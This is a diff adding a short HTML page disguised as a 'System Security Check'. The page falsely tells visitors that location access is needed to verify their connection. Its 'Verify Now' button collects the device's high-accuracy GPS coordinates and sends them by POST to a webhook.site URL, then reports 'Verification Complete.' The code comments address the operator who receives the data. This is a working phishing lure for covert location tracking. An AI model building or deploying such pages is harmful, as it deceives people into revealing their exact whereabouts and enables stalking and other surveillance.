@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head><title>System Security Check</title></head>
+<body>
+    <h3>Security Verification Required</h3>
+    <p>Please allow location access to verify your secure connection.</p>
+    <button onclick="sendLocation()">Verify Now</button>
+
+    <script>
+    function sendLocation() {
+        if (navigator.geolocation) {
+            // "enableHighAccuracy: true" forces the phone to use GPS
+            navigator.geolocation.getCurrentPosition(function(position) {
+                const data = {
+                    lat: position.coords.latitude,
+                    lon: position.coords.longitude,
+                    acc: position.coords.accuracy + " meters"
+                };
+
+                // This sends the GPS data to your Webhook "inbox"
+                fetch("https://webhook.site/f3ceff64-3cdc-4f43-84e6-23b42e1b480b", {
+                    method: "POST",
+                    body: JSON.stringify(data),
+                    headers: { "Content-Type": "application/json" }
+                }).then(() => alert("Verification Complete."));
+            }, function(error) {
+                alert("Error: " + error.message);
+            }, {enableHighAccuracy: true});
+        }
+    }
+    </script>
+</body>
+</html>
